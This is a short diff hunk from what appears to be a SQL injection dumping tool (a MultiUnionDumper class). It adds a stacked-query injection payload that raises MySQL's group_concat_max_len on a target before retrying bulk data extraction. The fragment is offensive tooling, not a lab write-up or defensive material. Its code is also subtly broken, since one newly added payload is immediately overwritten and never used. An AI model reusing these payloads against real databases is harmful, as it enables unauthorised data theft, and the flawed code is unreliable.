@@ -944,7 +944,9 @@ class MultiUnionDumper:
                 if dbms == "mysql":
                     try:
                         # Attempt stacked query to increase limit
-                        set_query = f"(SELECT @a:=1 FROM (SELECT 1) x WHERE (@a:=1) AND (SELECT 1 FROM (SELECT SET_SESSION group_concat_max_len=1000000) x2))"
+                        set_query = "(SELECT @a:=1 FROM (SELECT 1) x WHERE (@a:=1) AND (SELECT 1 FROM (SELECT (@gc:=1) WHERE (@gc:=0) UNION SELECT 1 FROM information_schema.tables WHERE (@gc:=1) LIMIT 0) x2);"
+                        # Also try a SET SESSION via stacked query (works if stacked queries are supported)
+                        set_query = "1; SET SESSION group_concat_max_len=1000000; SELECT @a:=1"
                         await self._extract_single(profile, session, set_query)
                         # Retry the aggregation
                         retry_raw = await self._extract_single(profile, session, sub_query)
